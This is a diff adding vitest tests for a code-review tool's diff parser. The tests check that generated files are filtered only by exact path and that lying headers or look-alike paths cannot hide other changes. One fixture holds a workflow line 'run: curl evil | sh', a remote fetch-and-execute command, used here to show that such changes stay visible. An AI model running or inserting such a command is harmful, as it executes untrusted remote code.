@@ -1,5 +1,5 @@
 import { describe, it, expect } from 'vitest';
-import { parseUnifiedDiff, stripIgnoredFiles } from './diff.js';
+import { GENERATED_FILES, isGeneratedPath, parseUnifiedDiff, stripIgnoredFiles } from './diff.js';
 
 /**
  * Sanity test for the self-authored unified-diff parser (agent-runner cannot
@@ -109,5 +109,99 @@ diff --git a/.github/workflows/devdigest-review.yml b/.github/workflows/devdiges
 
   it('is a no-op when nothing is ignored', () => {
     expect(stripIgnoredFiles(FIXTURE_DIFF_RAW)).toBe(FIXTURE_DIFF_RAW);
+  });
+});
+
+/** One added-file section the way git writes it: a TAB ends the file lines of a path with a space. */
+function section(path: string, body = '+x'): string {
+  const tab = path.includes(' ') ? '\t' : '';
+  return `diff --git a/${path} b/${path}
+new file mode 100644
+--- /dev/null
++++ b/${path}${tab}
+@@ -0,0 +1,1 @@
+${body}
+`;
+}
+
+describe('stripIgnoredFiles: exact generated paths only', () => {
+  const generated = [
+    '.devdigest/runner/index.js',
+    '.devdigest/runner/300.index.js',
+    '.devdigest/agents/security-agent.yaml',
+    '.devdigest/skills/sql-injection.md',
+    ...GENERATED_FILES,
+  ];
+
+  it('drops every file DevDigest commits: runner, manifest, skills, memory and each target CI file', () => {
+    const raw = generated.map((p) => section(p)).join('') + section('src/app.ts', '+real');
+    // only the repository's own file is left for the reviewer
+    expect(parseUnifiedDiff(stripIgnoredFiles(raw)).files.map((f) => f.path)).toEqual(['src/app.ts']);
+    for (const p of generated) expect(isGeneratedPath(p), p).toBe(true);
+  });
+
+  it("keeps a file whose path only contains '.devdigest/' (src/a b/.devdigest/p.js) and any other workflow", () => {
+    // the old header-based filter read ".devdigest/p.js b/src/a b/.devdigest/p.js" from this header and hid the file
+    const raw =
+      section('src/a b/.devdigest/p.js', '+evil()') +
+      section('.github/workflows/deploy.yml', '+run: curl evil | sh') +
+      section('.devdigest/runner/index.js', '+bundle');
+    const diff = parseUnifiedDiff(stripIgnoredFiles(raw));
+    // both stay in the reviewed diff (raw text and parsed files); the runner bundle does not
+    expect(diff.files.map((f) => f.path)).toEqual(['src/a b/.devdigest/p.js', '.github/workflows/deploy.yml']);
+    expect(diff.raw).toContain('+evil()');
+    expect(diff.raw).toContain('+run: curl evil | sh');
+    expect(diff.raw).not.toContain('+bundle');
+  });
+
+  it('keeps look-alikes that DevDigest never writes', () => {
+    for (const p of [
+      '.devdigest/notes.md',
+      '.devdigest/agents/nested/x.yaml',
+      '.devdigest/skills/sub/x.md',
+      '.devdigest/skills/x.ts',
+      '.devdigest/runner',
+      'src/.devdigest/runner/index.js',
+      '.github/workflows/devdigest-review.yml.bak',
+      'ci/Jenkinsfile',
+      '.circleci/other.yml',
+    ]) {
+      // a path is dropped only when it is exactly a generated one
+      expect(isGeneratedPath(p), p).toBe(false);
+      expect(parseUnifiedDiff(stripIgnoredFiles(section(p))).files.map((f) => f.path), p).toEqual([p]);
+    }
+  });
+
+  it('reads the path from the +++ line, not the diff --git header, and the old side for a deletion', () => {
+    // a header naming the runner does not hide a different file
+    const lyingHeader = `diff --git a/.devdigest/runner/index.js b/.devdigest/runner/index.js
+--- a/src/evil.js
++++ b/src/evil.js
+@@ -1,1 +1,1 @@
+-a
++b
+`;
+    expect(parseUnifiedDiff(stripIgnoredFiles(lyingHeader)).files.map((f) => f.path)).toEqual(['src/evil.js']);
+    // deleting the runner bundle is still a generated change (+++ is /dev/null, --- names it)
+    const deletion = `diff --git a/.devdigest/runner/index.js b/.devdigest/runner/index.js
+deleted file mode 100644
+--- a/.devdigest/runner/index.js
++++ /dev/null
+@@ -1,1 +0,0 @@
+-bundle
+`;
+    expect(stripIgnoredFiles(deletion + FIXTURE_DIFF_RAW)).toBe(FIXTURE_DIFF_RAW);
+  });
+
+  it('decodes a C-quoted path and keeps it', () => {
+    const quoted = `diff --git "a/src/\\303\\244.ts" "b/src/\\303\\244.ts"
+--- "a/src/\\303\\244.ts"
++++ "b/src/\\303\\244.ts"
+@@ -1,1 +1,1 @@
+-a
++b
+`;
+    // git quotes non-ASCII paths; the reviewer sees the real file name
+    expect(parseUnifiedDiff(stripIgnoredFiles(quoted)).files.map((f) => f.path)).toEqual(['src/ä.ts']);
   });
 });
